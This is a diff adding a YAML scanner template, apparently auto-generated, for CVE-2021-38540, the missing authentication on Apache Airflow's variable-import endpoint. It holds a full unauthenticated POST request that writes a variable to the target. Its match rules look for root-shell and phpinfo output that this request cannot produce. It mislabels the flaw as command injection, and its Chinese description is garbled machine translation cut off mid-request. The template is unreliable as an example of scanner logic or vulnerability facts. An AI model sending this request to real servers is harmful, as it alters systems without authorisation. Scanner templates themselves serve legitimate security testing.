@@ -1,0 +1,142 @@
+Id:
+VulnIde: 'vuln-Tss-5446'
+Name: 'CVE-2021-38540-Apache Airflow 授权问题漏洞'
+CVEId: 'CVE-2021-38540'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/variable/varimport'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:91.0) Gecko/20100101 Firefox/91.0
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,*/*;q=0.8
+      Content-Type: multipart/form-data; boundary=---------------------------33976360506209910502051128075
+      Sec-Fetch-User: ?1
+      Te: trailers
+    PostData: |-
+      -----------------------------33976360506209910502051128075
+      Content-Disposition: form-data; name="csrf_token"
+      -----------------------------33976360506209910502051128075
+      Content-Disposition: form-data; name="file"; filename="variables.json"
+      Content-Type: application/json
+      {
+      "kafka_captainhook_user": "testCaptain"
+      }
+      -----------------------------33976360506209910502051128075--
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】CVE-2021-38540-Apache Airflow 授权问题漏洞
+  
+  【复现要点（语料节选）】
+  %3Cp%3E#UTE-2021-38540概念验证%3Cbr%3E
+  关键组件上缺少身份验证（称为UTE-2021-38540）%3C/p%3E
+  %3Cp%3E#关于这个错误：%3C/p%3E
+  %3Cp%3E变量导入端点不受AirFlow >=2.0.0，<2.1.3中的身份验证保护。这使得未经身份验证的用户可以访问该端点来添加/修改DAB中使用的Airstream变量，这可能会导致拒绝服务、信息泄露或远程代码执行。此问题影响Apache AirFlow >=2.0.0，<2.1.3。[UTE-2021-38540]%3C/p%3E
+  %3Cp%3E#关于此收件箱：%3C/p%3E
+  %3Cp%3E此Pod包含一个请求，该请求将在管理>变量[ List Variables ]下创建名为：kafka_Capainhook_user的变量%3C/p%3E
+  %3Ch1%3EPoC 来源 ：%3C/h1%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /variable/varimport HTTP/2
+  Host: airflow.example.com
+  User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:91.0) Gecko/20100101 Firefox/91.0
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,*/*;q=0.8
+  Accept-Encoding: gzip, deflate
+  Content-Type: multipart/form-data; boundary=---------------------------33976360506209910502051128075
+  Content-Length: 398
+  Origin: https://airflow.example.com
+  Upgrade-Insecure-Requests: 1
+  Sec-Fetch-Dest: document
+  Sec-Fetch-Mode: navigate
+  Sec-Fetch-Site: same-origin
+  Sec-Fetch-User: ?1
+  Te: trailers
+  -----------------------------33976360506209910502051128075
+  Content-Disposition: form-data; name="csrf_token"
+  -----------------------------33976360506209910502051128075
+  Content-Disposition
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-9278）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=109278
+  https://github.com/Captain-v-hook/PoC-for-CVE-2021-38540-
+  https://nvd.nist.gov/vuln/detail/CVE-2021-38540
+  https://nvd.nist.gov/vuln/detail/CVE-2021-38540%3C/a%3E%3Cbr%3E
+  https://lists.apache.org/thread.html/rac2ed9118f64733e47b4f1e82ddc8c8020774698f13328ca742b03a2@%3Cannounce.apache.org%3E
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CVE-2021-38540-Apache Airflow 授权问题漏洞
+    Description: |
+      【语料描述】CVE-2021-38540-Apache Airflow 授权问题漏洞
+      
+      【复现要点（语料节选）】
+      %3Cp%3E#UTE-2021-38540概念验证%3Cbr%3E
+      关键组件上缺少身份验证（称为UTE-2021-38540）%3C/p%3E
+      %3Cp%3E#关于这个错误：%3C/p%3E
+      %3Cp%3E变量导入端点不受AirFlow >=2.0.0，<2.1.3中的身份验证保护。这使得未经身份验证的用户可以访问该端点来添加/修改DAB中使用的Airstream变量，这可能会导致拒绝服务、信息泄露或远程代码执行。此问题影响Apache AirFlow >=2.0.0，<2.1.3。[UTE-2021-38540]%3C/p%3E
+      %3Cp%3E#关于此收件箱：%3C/p%3E
+      %3Cp%3E此Pod包含一个请求，该请求将在管理>变量[ List Variables ]下创建名为：kafka_Capainhook_user的变量%3C/p%3E
+      %3Ch1%3EPoC 来源 ：%3C/h1%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /variable/varimport HTTP/2
+      Host: airflow.example.com
+      User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:91.0) Gecko/20100101 Firefox/91.0
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,*/*;q=0.8
+      Accept-Encoding: gzip, deflate
+      Content-Type: multipart/form-data; boundary=---------------------------33976360506209910502051128075
+      Content-Length: 398
+      Origin: https://airflow.example.com
+      Upgrade-Insecure-Requests: 1
+      Sec-Fetch-Dest: document
+      Sec-Fetch-Mode: navigate
+      Sec-Fetch-Site: same-origin
+      Sec-Fetch-User: ?1
+      Te: trailers
+      -----------------------------33976360506209910502051128075
+      Content-Disposition: form-data; name="csrf_token"
+      -----------------------------33976360506209910502051128075
+      Content-Disposition
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-9278）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-9278)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-9278). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
